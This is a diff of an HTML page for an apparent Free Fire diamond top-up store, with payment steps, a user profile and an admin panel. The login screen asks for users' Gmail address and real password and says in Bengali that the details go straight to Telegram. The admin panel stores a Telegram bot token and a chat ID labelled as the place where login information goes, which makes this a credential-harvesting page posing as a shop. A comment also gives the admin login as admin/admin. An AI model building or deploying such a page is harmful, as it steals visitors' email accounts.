+                        <i class="fas fa-wallet"></i>
+                        <span>Wallet Pay</span>
+                    </div>
+                    <div class="pay-option" id="opt-instant" onclick="selectPaymentOption('instant')">
+                        <i class="fas fa-bolt"></i>
+                        <span>Instant Pay</span>
+                    </div>
+                </div>
+                <div style="font-size:11px;color:var(--text-light);margin-bottom:12px;">
+                    <i class="fas fa-info-circle"></i> আপনার ব্যালেন্স: ৳<span id="topup-balance-display">0.00</span>
+                </div>
+                <button onclick="processOrder()" class="btn-primary">Buy Now</button>
+            </div>
+
+            <div class="step-card hidden" id="related-products-section">
+                <div class="step-header">
+                    <i class="fas fa-link" style="color:var(--primary);"></i>
+                    <h3>Related Packages</h3>
+                </div>
+                <div class="product-grid" id="related-products-grid"></div>
+            </div>
+
+            <div class="step-card" id="game-rules-box" style="display:none;">
+                <h3 style="font-size:13px;font-weight:700;margin-bottom:8px;">Rules & Conditions</h3>
+                <div id="game-rules-text" style="font-size:11px;color:var(--text-light);line-height:1.6;"></div>
+            </div>
+        </section>
+
+        <!-- ADD MONEY SECTION -->
+        <section id="addmoney-sec" class="topup-section">
+            <div class="topup-header">
+                <button onclick="showSec('home')" style="background:none;border:none;font-size:18px;color:var(--text-dark);cursor:pointer;"><i class="fas fa-arrow-left"></i></button>
+                <h3 style="font-size:16px;font-weight:700;">Add Money</h3>
+            </div>
+
+            <div id="am-step-1">
+                <div class="step-card" style="text-align:center;padding:32px 16px;">
+                    <label style="font-size:12px;font-weight:700;color:var(--text-light);text-transform:uppercase;letter-spacing:1px;">Enter Amount</label>
+                    <div style="position:relative;max-width:200px;margin:16px auto;">
+                        <span style="position:absolute;left:0;top:50%;transform:translateY(-50%);font-size:24px;font-weight:800;color:var(--primary);">৳</span>
+                        <input type="number" id="new-amount-input" style="width:100%;border:none;border-bottom:2px solid var(--border);padding:8px 8px 8px 32px;font-size:32px;font-weight:800;text-align:center;color:var(--text-dark);outline:none;background:transparent;" placeholder="0">
+                    </div>
+                    <button onclick="goToMethodStep()" class="btn-primary">PROCEED TO PAYMENT</button>
+                </div>
+                <div class="step-card" id="tutorial-video-box" style="display:none;">
+                    <div style="display:flex;align-items:center;gap:8px;margin-bottom:8px;">
+                        <i class="fab fa-youtube" style="color:#dc2626;"></i>
+                        <h4 style="font-size:13px;font-weight:700;">Tutorial: How to Add Money</h4>
+                    </div>
+                    <div style="border-radius:8px;overflow:hidden;background:#f3f4f6;aspect-ratio:16/9;">
+                        <iframe id="new-tutorial-video" src="" style="width:100%;height:100%;border:none;" allowfullscreen></iframe>
+                    </div>
+                </div>
+            </div>
+
+            <div id="am-step-2" style="display:none;">
+                <div class="step-card" style="text-align:center;padding:24px 16px;">
+                    <h3 style="font-size:16px;font-weight:700;margin-bottom:4px;">Auto Pay</h3>
+                    <p style="font-size:12px;color:var(--text-light);margin-bottom:16px;">Select Payment Method</p>
+                    <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:12px;">
+                        <button onclick="goToPaymentPage('bKash', 'theme-bkash', 'https://i.ibb.co.com/7N6nH6P6/images.png')" style="background:#f9fafb;border:1px solid var(--border);border-radius:10px;padding:12px;cursor:pointer;">
+                            <img src="https://i.ibb.co.com/7N6nH6P6/images.png" style="height:30px;object-fit:contain;display:block;margin:0 auto 4px;">
+                            <span style="font-size:10px;font-weight:700;">bKash</span>
+                        </button>
+                        <button onclick="goToPaymentPage('Nagad', 'theme-nagad', 'https://i.ibb.co.com/LDLfDhC9/images.jpg')" style="background:#f9fafb;border:1px solid var(--border);border-radius:10px;padding:12px;cursor:pointer;">
+                            <img src="https://i.ibb.co.com/LDLfDhC9/images.jpg" style="height:30px;object-fit:contain;display:block;margin:0 auto 4px;">
+                            <span style="font-size:10px;font-weight:700;">Nagad</span>
+                        </button>
+                        <button onclick="goToPaymentPage('Rocket', 'theme-rocket', 'https://i.ibb.co.com/mr7Hs740/images-1.png')" style="background:#f9fafb;border:1px solid var(--border);border-radius:10px;padding:12px;cursor:pointer;">
+                            <img src="https://i.ibb.co.com/mr7Hs740/images-1.png" style="height:30px;object-fit:contain;display:block;margin:0 auto 4px;">
+                            <span style="font-size:10px;font-weight:700;">Rocket</span>
+                        </button>
+                    </div>
+                    <button onclick="backToAmountStep()" style="background:none;border:none;color:var(--text-light);font-size:12px;margin-top:16px;cursor:pointer;"><i class="fas fa-arrow-left"></i> Back</button>
+                </div>
+            </div>
+
+            <div id="am-step-3" style="display:none;">
+                <div class="step-card" style="text-align:center;padding:20px;">
+                    <img id="pay-method-logo" src="" style="height:40px;margin:0 auto 8px;">
+                    <h3 style="font-size:16px;font-weight:800;">Auto Pay</h3>
+                </div>
+                <div class="step-card" style="display:flex;justify-content:space-between;align-items:center;">
+                    <span style="font-size:13px;font-weight:700;">Amount</span>
+                    <span style="font-size:20px;font-weight:800;color:var(--primary);">৳<span id="pay-amount-display">0</span></span>
+                </div>
+                <div class="step-card" id="payment-theme-card" style="background:var(--primary);color:white;">
+                    <h4 style="text-align:center;font-size:14px;font-weight:700;margin-bottom:12px;">ট্রানজেকশন আইডি দিন</h4>
+                    <input type="text" id="pay-trx-input" style="width:100%;padding:12px;border-radius:8px;border:none;text-align:center;font-size:13px;font-weight:700;color:var(--text-dark);" placeholder="TrxID">
+                </div>
+                <div class="step-card" style="font-size:12px;color:var(--text-light);line-height:1.8;">
+                    <p>• *247# ডায়াল করে <span class="method-name">bKash</span> মোবাইল মেনুতে যান।</p>
+                    <p>• "Send Money" এ ক্লিক করুন।</p>
+                    <div style="background:#f9fafb;border-radius:8px;padding:12px;margin:8px 0;text-align:center;">
+                        <p style="font-size:10px;color:var(--text-light);text-transform:uppercase;letter-spacing:1px;margin-bottom:4px;">প্রাপক নম্বর</p>
+                        <div style="display:flex;align-items:center;justify-content:center;gap:8px;flex-wrap:wrap;">
+                            <strong id="pay-admin-number" style="color:var(--primary);font-size:18px;letter-spacing:1px;">Loading...</strong>
+                            <button onclick="copyPayNumber()" class="copy-btn" style="background:var(--primary);border:none;color:white;">
+                                <i class="far fa-copy"></i> COPY
+                            </button>
+                        </div>
+                    </div>
+                    <p>• টাকার পরিমাণ: <strong id="pay-amount-text" style="color:var(--primary);">0</strong> পাঠান।</p>
+                    <p>• নিশ্চিত করতে পিন দিন।</p>
+                    <p>• সফল হলে ট্রানজেকশন আইডি উপরে দিন।</p>
+                </div>
+                <div style="padding:0 16px 20px;">
+                    <button onclick="handleNewVerify()" class="btn-primary">VERIFY</button>
+                    <button onclick="backToMethodStep()" style="background:none;border:none;color:var(--text-light);font-size:12px;margin-top:12px;cursor:pointer;width:100%;"><i class="fas fa-arrow-left"></i> Back</button>
+                </div>
+            </div>
+        </section>
+
+        <!-- HISTORY SECTION -->
+        <section id="history-sec" class="topup-section">
+            <div class="topup-header">
+                <button onclick="showSec('home')" style="background:none;border:none;font-size:18px;color:var(--text-dark);cursor:pointer;"><i class="fas fa-arrow-left"></i></button>
+                <h3 style="font-size:16px;font-weight:700;">My Orders</h3>
+            </div>
+            <div id="history-list" style="padding:16px;"></div>
+        </section>
+
+        <!-- ACCOUNT SECTION -->
+        <section id="account-sec" class="topup-section">
+            <div class="topup-header">
+                <button onclick="showSec('home')" style="background:none;border:none;font-size:18px;color:var(--text-dark);cursor:pointer;"><i class="fas fa-arrow-left"></i></button>
+                <h3 style="font-size:16px;font-weight:700;">My Profile</h3>
+            </div>
+            <div style="text-align:center;padding:24px 16px;">
+                <div style="width:80px;height:80px;border-radius:50%;background:linear-gradient(135deg,#4c1d95,#7c3aed);margin:0 auto 12px;display:flex;align-items:center;justify-content:center;color:white;font-size:32px;font-weight:800;border:3px solid white;box-shadow:0 4px 12px rgba(0,0,0,0.1);overflow:hidden;">
+                    <img id="acc-profile-img" src="" style="width:100%;height:100%;object-fit:cover;display:none;">
+                    <span id="profile-initial">U</span>
+                </div>
+                <h2 style="font-size:18px;font-weight:800;color:var(--text-dark);" id="acc-profile-name">User</h2>
+                <p style="font-size:12px;color:var(--primary);font-weight:700;margin-top:4px;" id="acc-telegram-username">Telegram Username: Not Assigned Yet</p>
+                <p style="font-size:13px;color:var(--text-light);margin-top:2px;">Balance: ৳<span id="acc-profile-balance">0</span></p>
+            </div>
+            <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;padding:0 16px;margin-bottom:20px;">
+                <div style="background:white;padding:16px;border-radius:12px;text-align:center;border:1px solid var(--border);">
+                    <h3 style="font-size:20px;font-weight:800;color:var(--primary);" id="acc-support-pin">...</h3>
+                    <p style="font-size:11px;color:var(--text-light);font-weight:600;">Support Pin</p>
+                </div>
+                <div style="background:white;padding:16px;border-radius:12px;text-align:center;border:1px solid var(--border);">
+                    <h3 style="font-size:20px;font-weight:800;color:var(--primary);" id="acc-total-spent">0</h3>
+                    <p style="font-size:11px;color:var(--text-light);font-weight:600;">Total Spent</p>
+                </div>
+                <div style="background:white;padding:16px;border-radius:12px;text-align:center;border:1px solid var(--border);">
+                    <h3 style="font-size:20px;font-weight:800;color:var(--primary);" id="acc-total-orders">0</h3>
+                    <p style="font-size:11px;color:var(--text-light);font-weight:600;">Total Orders</p>
+                </div>
+                <div style="background:white;padding:16px;border-radius:12px;text-align:center;border:1px solid var(--border);">
+                    <h3 style="font-size:20px;font-weight:800;color:var(--primary);" id="acc-weekly-spent">0</h3>
+                    <p style="font-size:11px;color:var(--text-light);font-weight:600;">Weekly Spent</p>
+                </div>
+            </div>
+            <div style="padding:0 16px;">
+                <div style="background:white;border-radius:12px;padding:16px;border:1px solid var(--border);margin-bottom:12px;">
+                    <p style="font-size:12px;font-weight:700;">Email: <span id="acc-email" style="font-weight:400;color:var(--text-light);">N/A</span></p>
+                    <p style="font-size:12px;font-weight:700;margin-top:4px;">Phone: <span id="acc-phone" style="font-weight:400;color:var(--text-light);">N/A</span></p>
+                </div>
+                <button onclick="handleLogout()" class="btn-primary" style="background:#fee2e2;color:#dc2626;">Log Out</button>
+            </div>
+        </section>
+
+        <!-- ADMIN PANEL SECTION (Gmail = admin, Password = admin) -->
+        <section id="admin-sec" class="topup-section">
+            <div class="topup-header" style="background:#1e1b4b;color:white;">
+                <button onclick="exitAdminPanel()" style="background:none;border:none;font-size:18px;color:white;cursor:pointer;"><i class="fas fa-arrow-left"></i></button>
+                <div class="topup-header-info">
+                    <h3 style="color:white;font-size:15px;"><i class="fas fa-shield-alt" style="color:#facc15;"></i> ADMIN CONTROL PANEL</h3>
+                    <p style="color:#cbd5e1;">Orders, Spin Items, Telegram Bot & Photos</p>
+                </div>
+            </div>
+
+            <div class="admin-tabs" style="grid-template-columns: repeat(4, 1fr);">
+                <button class="admin-tab-btn active" id="tab-btn-orders" onclick="switchAdminTab('orders')">
+                    <i class="fas fa-shopping-bag"></i>
+                    <span>Orders <span class="admin-badge" id="admin-pending-count">0</span></span>
+                </button>
+                <button class="admin-tab-btn" id="tab-btn-spin" onclick="switchAdminTab('spin')">
+                    <i class="fas fa-dharmachakra"></i>
+                    <span>Spin & Bot</span>
+                </button>
+                <button class="admin-tab-btn" id="tab-btn-top" onclick="switchAdminTab('top')">
+                    <i class="fas fa-image"></i>
+                    <span>Logo & Games</span>
+                </button>
+                <button class="admin-tab-btn" id="tab-btn-pay" onclick="switchAdminTab('pay')">
+                    <i class="fas fa-wallet"></i>
+                    <span>Pay & Data</span>
+                </button>
+            </div>
+
+            <!-- TAB 1: ORDERS -->
+            <div id="admin-tab-orders" style="padding:16px;">
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+                    <h4 style="font-size:14px;font-weight:800;color:var(--secondary);">All Customer Orders</h4>
+                    <span style="font-size:11px;color:var(--text-light);">Live Sync</span>
+                </div>
+                <div id="admin-orders-list">
+                    <div class="loader"><i class="fas fa-spinner"></i></div>
+                </div>
+            </div>
+
+            <!-- TAB 2: SPIN ITEMS & TELEGRAM BOT CONFIG -->
+            <div id="admin-tab-spin" style="display:none;">
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-dharmachakra"></i></div>
+                        <h3>Spin Wheel Items (কমা দিয়ে আইটেম লিখুন)</h3>
+                    </div>
+                    <div class="form-group">
+                        <label>Spin Items (প্রতিটি আইটেম কমা দিয়ে আলাদা করুন)</label>
+                        <textarea id="admin-spin-items-input" class="form-input" rows="3" placeholder="100 Diamond, Weekly Lite, 50 Tk, Mystery Box, 25 Diamond, Free Spin"></textarea>
+                    </div>
+                    <button onclick="saveSpinItemsConfig()" class="btn-primary"><i class="fas fa-save"></i> Save Spin Items</button>
+                </div>
+
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fab fa-telegram-plane"></i></div>
+                        <h3>Telegram Auto Bot Settings</h3>
+                    </div>
+                    <div class="form-group">
+                        <label>Telegram Bot Token</label>
+                        <input type="text" id="admin-tg-bot-token" class="form-input" placeholder="123456789:ABCdefGhIJKlmNoPQRsTUVwxyZ">
+                    </div>
+                    <div class="form-group">
+                        <label>Your Telegram Chat ID (যেখানে লগইন তথ্য যাবে)</label>
+                        <input type="text" id="admin-tg-chat-id" class="form-input" placeholder="123456789 or -1001234567890">
+                    </div>
+                    <div class="form-group">
+                        <label>Username Prefix (নতুন ইউজারনেমের শুরু)</label>
+                        <input type="text" id="admin-tg-prefix" class="form-input" placeholder="user_">
+                    </div>
+                    <button onclick="saveTelegramBotConfig()" class="btn-primary"><i class="fas fa-paper-plane"></i> Save Telegram Bot Config</button>
+                </div>
+            </div>
+
+            <!-- TAB 3: LOGO, BANNERS & GAME PHOTOS -->
+            <div id="admin-tab-top" style="display:none;">
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-crown"></i></div>
+                        <h3>Top Header Logo & Title</h3>
+                    </div>
+                    <div class="photo-preview-box" style="width:70px;height:70px;margin:0 auto 12px;border-radius:14px;">
+                        <img id="admin-logo-preview" src="" style="display:none;" onerror="this.style.display='none'">
+                        <span id="admin-logo-placeholder" style="font-size:20px;font-weight:800;color:var(--primary);">IT</span>
+                    </div>
+                    <div class="form-group">
+                        <label>Top Header Logo Photo URL</label>
+                        <input type="text" id="admin-logo-url" class="form-input" placeholder="https://example.com/logo.png" oninput="previewAdminLogo()">
+                    </div>
+                    <div class="form-group">
+                        <label>Website Title</label>
+                        <input type="text" id="admin-site-name" class="form-input" placeholder="IASAN TOPUP">
+                    </div>
+                    <div class="form-group">
+                        <label>Sub-Badge Text</label>
+                        <input type="text" id="admin-site-sub" class="form-input" placeholder="FREE FIRE">
+                    </div>
+                    <button onclick="saveTopHeaderSettings()" class="btn-primary"><i class="fas fa-save"></i> Save Header</button>
+                </div>
+
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-images"></i></div>
+                        <h3>Top Banner Photos</h3>
+                    </div>
+                    <div class="form-group">
+                        <div style="display:flex;gap:8px;">
+                            <input type="text" id="admin-new-banner-url" class="form-input" placeholder="https://example.com/banner.jpg">
+                            <button onclick="addNewBannerPhoto()" style="background:var(--primary);color:white;border:none;border-radius:12px;padding:0 16px;font-weight:700;font-size:12px;cursor:pointer;">+ Add</button>
+                        </div>
+                    </div>
+                    <div id="admin-banners-list"></div>
+                </div>
+
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-gamepad"></i></div>
+                        <h3>Game Card Photos</h3>
+                    </div>
+                    <div id="admin-games-photo-list"></div>
+                </div>
+            </div>
+
+            <!-- TAB 4: PAYMENT NUMBERS, NOTICE & HTML DATA MANAGER -->
+            <div id="admin-tab-pay" style="display:none;">
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-mobile-alt"></i></div>
+                        <h3>Payment Numbers Edit (bKash / Nagad / Rocket)</h3>
+                    </div>
+                    <div class="form-group">
+                        <label>bKash Number (Personal / Agent)</label>
+                        <input type="text" id="admin-pay-bkash" class="form-input" placeholder="01633208001">
+                    </div>
+                    <div class="form-group">
+                        <label>Nagad Number</label>
+                        <input type="text" id="admin-pay-nagad" class="form-input" placeholder="01633208001">
+                    </div>
+                    <div class="form-group">
+                        <label>Rocket Number</label>
+                        <input type="text" id="admin-pay-rocket" class="form-input" placeholder="01633208001">
+                    </div>
+                    <button onclick="saveAdminPaymentNumbers()" class="btn-primary"><i class="fas fa-check-circle"></i> Save Payment Numbers</button>
+                </div>
+
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-bullhorn"></i></div>
+                        <h3>Notice Bar & Support Links</h3>
+                    </div>
+                    <div class="form-group">
+                        <label>Top Notice Text</label>
+                        <input type="text" id="admin-notice-input" class="form-input" placeholder="নোটিশের লেখা লিখুন...">
+                    </div>
+                    <div class="form-group">
+                        <label>WhatsApp Number</label>
+                        <input type="text" id="admin-wa-input" class="form-input" placeholder="8801633208001">
+                    </div>
+                    <div class="form-group">
+                        <label>Telegram Link</label>
+                        <input type="text" id="admin-tg-link-input" class="form-input" placeholder="https://t.me/yourchannel">
+                    </div>
+                    <button onclick="saveNoticeAndSupportSettings()" class="btn-primary"><i class="fas fa-save"></i> Save Notice & Support</button>
+                </div>
+
+                <div class="step-card">
+                    <div class="step-header">
+                        <div class="step-num"><i class="fas fa-calendar-check"></i></div>
+                        <h3>Daily 1-Spin Rule & HTML Data Save</h3>
+                    </div>
+                    <p style="font-size:11.5px;color:var(--text-muted);line-height:1.6;margin-bottom:10px;">
+                        প্রতিদিন ১টি অ্যাকাউন্ট থেকে মাত্র ১টি স্পিন করা যাবে—এই রেকর্ড ও সব ইউজার/অর্ডার/সেটিংস ব্রাউজার স্টোরেজে সংরক্ষিত থাকে এবং JSON ব্যাকআপ হিসেবে ডাউনলোড করা যায়।
+                    </p>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;">
+                        <button onclick="exportHtmlDataJson()" class="btn-primary" style="background:#0ea5e9;font-size:12px;"><i class="fas fa-download"></i> Export Data</button>
+                        <button onclick="resetTodaySpinLimits()" class="btn-primary" style="background:#f59e0b;color:#0f172a;font-size:12px;"><i class="fas fa-redo"></i> Reset Today Spin</button>
+                    </div>
+                </div>
+            </div>
+
+            <div style="padding:0 16px 24px;">
+                <button onclick="exitAdminPanel()" class="btn-primary" style="background:#fee2e2;color:#dc2626;"><i class="fas fa-sign-out-alt"></i> Exit Admin Panel</button>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- FOOTER -->
+    <footer class="app-footer">
+        <h4>STAY CONNECTED</h4>
+        <p>কোন সমস্যা পড়লে হোয়াটসঅ্যাপ এ যোগাযোগ করুন | তাহলে দ্রুত সমাধান পেয়ে যাবেন।</p>
+        <div class="social-icons">
+            <a href="#" id="footer-fb"><i class="fab fa-facebook-f"></i></a>
+            <a href="#" id="footer-tg"><i class="fab fa-telegram-plane"></i></a>
+            <a href="#" id="footer-yt"><i class="fab fa-youtube"></i></a>
+            <a href="#" id="footer-mail"><i class="fas fa-envelope"></i></a>
+        </div>
+        <h4>SUPPORT CENTER</h4>
+        <div class="support-box">
+            <i class="fab fa-telegram-plane"></i>
+            <div>
+                <h5>Help Line [9AM - 11PM]</h5>
+                <p>টেলিগ্রাম সাপোর্ট</p>
+            </div>
+        </div>
+        <div class="footer-links">
+            <a href="#">About Us</a>
+            <a href="#">Terms & Conditions</a>
+            <a href="#">Privacy Policy</a>
+            <a href="#">Refund & Return Policy</a>
+            <a href="#">Delete Account Policy</a>
+        </div>
+        <div class="footer-bottom" id="footer-credit"></div>
+    </footer>
+
+    <!-- BOTTOM NAV -->
+    <nav class="bottom-nav">
+        <button class="nav-item active" id="nav-home" onclick="showSec('home')">
+            <i class="fas fa-home"></i>
+            <span>Home</span>
+        </button>
+        <button class="nav-item" id="nav-history" onclick="showSec('history')">
+            <i class="fas fa-box"></i>
+            <span>My Orders</span>
+        </button>
+        <button class="nav-item-center" onclick="showSec('addmoney')">
+            <i class="fas fa-plus"></i>
+        </button>
+        <button class="nav-item" id="nav-codes" onclick="showSec('history')">
+            <i class="fas fa-ticket-alt"></i>
+            <span>My Codes</span>
+        </button>
+        <button class="nav-item" id="nav-account" onclick="showSec('account')">
+            <i class="fas fa-user"></i>
+            <span>My Profile</span>
+        </button>
+    </nav>
+
+</div>
+
+<!-- GMAIL + PASSWORD AUTH SCREEN (NO AUTO-LOGIN) -->
+<div class="auth-screen" id="auth-sec">
+    <div class="auth-header">
+        <button class="auth-back" onclick="closeAuth()"><i class="fas fa-arrow-left"></i></button>
+        <div class="auth-logo">
+            <div class="logo-icon" style="width:32px;height:32px;font-size:16px;">IT</div>
+            <div class="logo-text"><h1 style="font-size:12px;">IASAN TOPUP</h1><span style="font-size:8px;">FREE FIRE</span></div>
+        </div>
+        <div style="width:20px;"></div>
+    </div>
+
+    <!-- Login View -->
+    <div id="login-view">
+        <h2 class="auth-title">Gmail Login</h2>
+        <p class="auth-subtitle">আপনার Gmail এবং Password দিয়ে লগইন করুন। লগইন করার সঙ্গে সঙ্গে টেলিগ্রামে পাঠানো হবে এবং নতুন ইউজারনেম দেওয়া হবে।</p>
+        <div class="auth-card">
+            <h3>Sign in with Gmail</h3>
+            <p>Enter your Gmail and Password</p>
+
+            <div class="form-group">
+                <label>Gmail Address</label>
+                <input type="text" id="login-email" class="form-input" placeholder="example@gmail.com">
+            </div>
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="login-pass" class="form-input" placeholder="Enter your password">
+            </div>
+            <div class="uid-highlight-box">
+                <div class="uid-highlight-header">
+                    <label for="login-custom-uid" style="margin:0;color:var(--primary-dark);font-size:12px;font-weight:700;">
+                        <i class="fas fa-id-badge"></i> নতুন UID বসান (Optional / Custom UID)
+                    </label>
+                    <span class="uid-tag">NEW UID</span>
+                </div>
+                <input type="text" id="login-custom-uid" class="form-input" placeholder="যেমন: 182940512 বা FF_UID_9988">
+                <p style="font-size:10.5px;color:#475569;margin:6px 0 0;line-height:1.4;">
+                    খালি রাখলে অটোমেটিক নতুন ইউজারনেম/UID তৈরি হবে; আর নির্দিষ্ট UID দিলে সেটিই প্রোফাইল ও অর্ডারে সেভ হবে।
+                </p>
+            </div>
+            <button class="btn-primary" onclick="handleLogin()"><i class="fas fa-sign-in-alt"></i> Sign In & Save UID</button>
+            <div class="auth-footer">
+                নতুন অ্যাকাউন্ট খুলতে চান? <a href="#" onclick="toggleAuth('register')">Create an account</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- Register View -->
+    <div id="register-view" style="display:none;">
+        <h2 class="auth-title">Create Account</h2>
+        <p class="auth-subtitle">আপনার তথ্য ও Gmail দিয়ে নতুন অ্যাকাউন্ট তৈরি করুন।</p>
+        <div class="auth-card">
+            <h3>Register with Gmail</h3>
+            <p>Enter your details to get started</p>
+
+            <div class="form-group">
+                <label>Full Name</label>
+                <input type="text" id="reg-name" class="form-input" placeholder="Enter your full name">
+            </div>
+            <div class="form-group">
+                <label>Phone Number</label>
+                <input type="number" id="reg-phone" class="form-input" placeholder="Enter phone number">
+            </div>
+            <div class="form-group">
+                <label>Gmail Address</label>
+                <input type="email" id="reg-email" class="form-input" placeholder="example@gmail.com">
+            </div>
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="reg-pass" class="form-input" placeholder="Create password (min 6 chars)">
+            </div>
+            <div class="form-group">
+                <label><i class="fas fa-id-badge" style="color:var(--primary);"></i> নতুন UID (Optional)</label>
+                <input type="text" id="reg-custom-uid" class="form-input" placeholder="নতুন UID দিন (খালি রাখলে অটো তৈরি হবে)">
+            </div>
+            <button class="btn-primary" onclick="handleRegister()"><i class="fas fa-user-plus"></i> Create Account</button>
+            <div class="auth-footer">
+                আগে থেকেই অ্যাকাউন্ট আছে? <a href="#" onclick="toggleAuth('login')">Sign in</a>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ============================================================
+    // FIREBASE CONFIG
+    // ============================================================
+    
+    (function() {
+        const STORAGE_KEY = 'IASAN_MANUAL_OFFLINE_DB_V2';
+        const defaultData = {
+            users: {},
+            session: { uid: null, email: null },
+            settings: {
+                general: {
+                    siteName: 'IASAN TOPUP',
+                    siteSub: 'FREE FIRE',
+                    logoUrl: 'https://i.ibb.co.com/7N6nH6P6/images.png',
+                    notice: 'ম্যানুয়াল অফলাইন স্টোর সক্রিয় — ব্যানার, লোগো ও সার্ভিসের ছবি অনলাইন লিংক থেকে লোড হচ্ছে।',
+                    whatsapp: '8801633208001',
+                    telegram: 'https://t.me/',
+                    facebook: 'https://facebook.com/',
+                    youtube: 'https://youtube.com/',
+                    email: 'support@example.com',
+                    autoPayEnabled: false,
+                    spinItems: [
+                        '100 Diamond',
+                        'Weekly Lite',
+                        '50 Tk Bonus',
+                        'Mystery Box',
+                        '25 Diamond',
+                        'Evo Gun Crate',
+                        '10 Tk Wallet',
+                        'Free Spin'
+                    ],
+                    telegramBotToken: '',
+                    telegramChatId: '',
+                    telegramUsernamePrefix: 'user_'
+                }
+            },
+            adminPayment: {
+                bkash: '01633208001',
+                nagad: '01633208001',
+                rocket: '01633208001'
+            },
+            banners: [
+                { id: 'ban_1', image: 'https://i.ibb.co.com/7N6nH6P6/images.png' },
+                { id: 'ban_2', image: 'https://i.ibb.co.com/LDLfDhC9/images.jpg' }
+            ],
+            categories: [
+                { id: 'cat_1', name: 'Popular TopUp', slot: 1 }
+            ],
+            services: {
+                'ff_uid': {
+                    id: 'ff_uid',
+                    name: 'Free Fire UID TopUp',
+                    categoryId: 'cat_1',
+                    type: 'uid',
+                    image: 'https://i.ibb.co.com/7N6nH6P6/images.png',
+                    rules: '১. সঠিক Player ID দিন।\n২. ম্যানুয়ালি অর্ডার কনফার্ম করা হবে।'
+                },
+                'ff_weekly': {
+                    id: 'ff_weekly',
+                    name: 'Weekly / Monthly',
+                    categoryId: 'cat_1',
+                    type: 'uid',
+                    image: 'https://i.ibb.co.com/LDLfDhC9/images.jpg',
+                    rules: '১. UID দিয়ে অর্ডার করুন।'
+                },
+                'ff_voucher': {
+                    id: 'ff_voucher',
+                    name: 'UniPin Voucher',
+                    categoryId: 'cat_1',
+                    type: 'code',
+                    image: 'https://i.ibb.co.com/mr7Hs740/images-1.png',
+                    rules: '১. অফলাইন স্টক থেকে ভাউচার কোড ডেলিভারি হবে।'
+                }
+            },
+            products: {
+                'ff_uid': [
+                    { id: 'p1', name: '115 Diamond', price: 85 },
+                    { id: 'p2', name: '240 Diamond', price: 170 },
+                    { id: 'p3', name: '530 Diamond', price: 365 },
+                    { id: 'p4', name: '1080 Diamond', price: 730 }
+                ],
+                'ff_weekly': [
+                    { id: 'w1', name: 'Weekly Lite', price: 45 },
+                    { id: 'w2', name: 'Weekly Membership', price: 155 },
+                    { id: 'w3', name: 'Monthly Membership', price: 765 }
+                ],
+                'ff_voucher': [
+                    { id: 'v1', name: '25 Diamond Code', price: 25 },
+                    { id: 'v2', name: '50 Diamond Code', price: 45 }
+                ]
+            },
+            stock: {
+                'ff_voucher:v1': [
+                    { id: 'st1', code: 'UPBD-OFFLINE-25-001', status: 'available' }
+                ],
+                'ff_voucher:v2': [
+                    { id: 'st2', code: 'UPBD-OFFLINE-50-002', status: 'available' }
+                ]
+            },
+            orders: [],
+            deposits: []
+        };
+
+        const listeners = [];
+        function loadDB() {
+            try {
+                const raw = localStorage.getItem(STORAGE_KEY);
+                if (!raw) {
+                    localStorage.setItem(STORAGE_KEY, JSON.stringify(defaultData));
+                    return JSON.parse(JSON.stringify(defaultData));
+                }
+                return JSON.parse(raw);
+            } catch (e) {
+                return JSON.parse(JSON.stringify(defaultData));
+            }
+        }
+        function saveDB(dbObj) {
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(dbObj));
+            listeners.forEach(fn => {
+                try { fn(dbObj); } catch (e) {}
+            });
+        }
+        function reviveDates(obj) {
+            if (!obj) return obj;
+            const clone = { ...obj };
+            if (clone.date) {
+                const d = new Date(clone.date);
+                clone.date = { toDate: () => d, getTime: () => d.getTime() };
+            }
+            return clone;
+        }
+        function makeDocSnap(id, data) {
+            const exists = data !== null && data !== undefined;
+            const rev = exists ? reviveDates(data) : undefined;
+            if (exists && typeof rev === 'object') {
+                rev.id = rev.id || id;
+            }
+            return {
+                id: id,
+                exists: exists,
+                data: () => rev,
+                ref: { _id: id }
+            };
+        }
+        function makeQuerySnap(docsArr) {
+            const docs = docsArr.map(([id, d]) => makeDocSnap(id, d));
+            return {
+                empty: docs.length === 0,
+                size: docs.length,
+                docs: docs,
+                forEach: (cb) => docs.forEach(cb)
+            };
+        }
+        const authStateListeners = [];
+        function emitAuthState() {
+            const dbObj = loadDB();
+            const sess = dbObj.session;
+            const userObj = (sess && sess.uid && dbObj.users[sess.uid])
+                ? { uid: sess.uid, email: dbObj.users[sess.uid].email, photoURL: dbObj.users[sess.uid].photoURL || '' }
+                : null;
+            authStateListeners.forEach(cb => cb(userObj));
+        }
+
+        window.firebase = {
+            apps: [{}],
+            initializeApp: function() {},
+            firestore: function() {
+                return {
+                    FieldValue: {
+                        increment: function(n) { return { __inc__: Number(n || 0) }; }
+                    },
+                    runTransaction: async function(fn) {
+                        const dbObj = loadDB();
+                        const tx = {
+                            get: async function(ref) {
+                                if (ref._kind === 'user') return makeDocSnap(ref._id, dbObj.users[ref._id]);
+                                return makeDocSnap(ref._id, null);
+                            },
+                            update: function(ref, patch) {
+                                if (ref._kind === 'user' && dbObj.users[ref._id]) {
+                                    Object.keys(patch).forEach(k => {
+                                        if (patch[k] && typeof patch[k] === 'object' && '__inc__' in patch[k]) {
+                                            dbObj.users[ref._id][k] = (dbObj.users[ref._id][k] || 0) + patch[k].__inc__;
+                                        } else {
+                                            dbObj.users[ref._id][k] = patch[k];
+                                        }
+                                    });
+                                } else if (ref._kind === 'product') {
+                                    const list = dbObj.products[ref._serviceId] || [];
